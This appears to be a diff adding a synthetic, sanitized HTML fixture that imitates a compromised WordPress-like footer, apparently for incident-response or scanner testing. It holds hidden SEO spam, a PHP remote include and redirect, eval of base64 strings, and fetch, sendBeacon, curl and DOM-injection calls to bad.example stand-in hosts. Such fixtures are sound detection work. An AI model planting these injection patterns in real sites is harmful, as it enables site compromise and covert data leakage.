@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR composite sample (#88 multi-carrier)</title></head>
+<body>
+<!-- compromised WP-like page composite (sanitized synthetic) -->
+<footer class="wp-footer">
+  <div style="position:absolute;left:-9999px;font-size:1px">
+    <a href="https://ir-hide.bad.example/seo">spam</a>
+  </div>
+  <?php
+  header("Location: https://ir-loc.bad.example/r");
+  include "https://ir-inc.bad.example/p.php";
+  eval(base64_decode("aHR0cHM6Ly9pci1iNjQuYmFkLmV4YW1wbGUvYg=="));
+  // remote I/O leftovers
+  file_get_contents("https://ir-fgc.bad.example/cfg");
+  curl_init("https://ir-curl.bad.example/c2");
+  ?>
+  <!-- comment-injected base64 dump -->
+  <!-- eval(base64_decode("aHR0cHM6Ly9pci1jb21tZW50LmJhZC5leGFtcGxlL2Q=")) -->
+  <!-- double-escaped entity SEO spam -->
+  <div style="display:none">&amp;#104;&amp;#116;&amp;#116;&amp;#112;&amp;#115;&amp;#58;&amp;#47;&amp;#47;&amp;#105;&amp;#114;&amp;#45;&amp;#101;&amp;#110;&amp;#116;&amp;#46;&amp;#98;&amp;#97;&amp;#100;&amp;#46;&amp;#101;&amp;#120;&amp;#97;&amp;#109;&amp;#112;&amp;#108;&amp;#101;&amp;#47;&amp;#101;</div>
+  <script>
+  fetch("https://ir-fetch.bad.example/b");
+  navigator.sendBeacon("https://ir-beacon.bad.example/h");
+  const u = `https://ir-tpl.bad.example/t`;
+  document.body.insertAdjacentHTML("beforeend", '<a href="https://ir-dom.bad.example/d">x</a>');
+  var l = document.createElement('link');
+  l.href = "https://ir-linkel.bad.example/s.css";
+  document.write('<img src="https://ir-write.bad.example/p.gif">');
+  </script>
+  <style>.x::after{content:url("https://ir-css.bad.example/c");}</style>
+  <script type="importmap">
+  {"imports":{"x":"https://ir-impmap.bad.example/m.js"}}
+  </script>
+  <link rel="modulepreload" href="https://ir-modpreload.bad.example/e.js">
+</footer>
+</body>
+</html>
